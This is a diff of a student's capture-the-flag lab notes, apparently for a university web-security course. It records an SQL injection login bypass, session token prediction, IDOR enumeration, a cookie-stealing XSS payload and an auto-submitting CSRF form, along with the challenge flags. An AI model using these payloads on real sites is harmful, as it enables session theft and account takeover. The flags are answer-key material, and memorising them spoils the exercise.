@@ -220,7 +220,7 @@ enumeration showed public, admin and backup shared
 -> root access 
 (Also see screenshots)
 
--- WEB 1 --
+-- WEB BASIC --
 SOURCE INSPECTION
 need to find cfg part a, b and c in underlying html code
 part a: in comment of deprecated layout module
@@ -263,6 +263,40 @@ Executed query:
 -> SELECT a.id, a.username, p.access_tier FROM accounts a LEFT JOIN privileges p ON p.account_id = a.id WHERE a.username='' OR p.access_tier = 'root' --' AND a.password='abc'
 
 -> IIK3100{SQL_1nj3ct10n_Byp4ss_L0g1c}
+
+-- WEB CLIENT --
+SESSION ANALYSIS
+Formula given:
+Token formula: SHA-256( username + str(user_id * 31337) )[:16]. You have all the inputs you need in the table above — apply the same formula for the admin account.
+
+Tried with admin user_id = 1
+-> SHA(admin31337) -> 08e9e0ce6a415634
+-> Flag: FLAG{s3ss10n_t0k3n_pr3d1ct3d_e9b557eb}
+
+OBJECT TRAVERSAL (IDOR)
+Trying the endpoint with diff user ids
+http://challenges.iik3100-h26.iaas.iik.ntnu.no:10001/ch2/api/profile/<user_id>
+-> user_id=1 (admin)
+-> {"email":"admin@ctf.local","fullname":"Admin User","id":1,"role":1,"secret":"FLAG{1d0r_pr0f1l3_trav3rs4l_d3b8304e}","username":"admin"}
+
+-> Flag: FLAG{1d0r_pr0f1l3_trav3rs4l_d3b8304e}
+
+SCRIPT INJECTION
+post message with image, src to nothing, on error cause fetch to url with cookie included
+-> message: <img src=x onerror="fetch('/ch3/collect data='+encodeURIComponent(document.cookie))">
+
+-> Flag: FLAG{x55_c00k13_st0l3n_9c9fb22b}
+
+REQUEST FORGERY
+created html page containing post form to endpoint
+-> html code:
+<form id="x" action="http://challenges.iik3100-h26.iaas.iik.ntnu.no:10001/ch4/action" method="POST">
+  <input name="cmd" value="grant_flag">
+  <input name="target" value="hugo">
+</form>
+<script>document.getElementById("x").submit();</script>
+
+-> flag: FLAG{csrf_4ct10n_forg3d_e5d72f35}
 
 
 
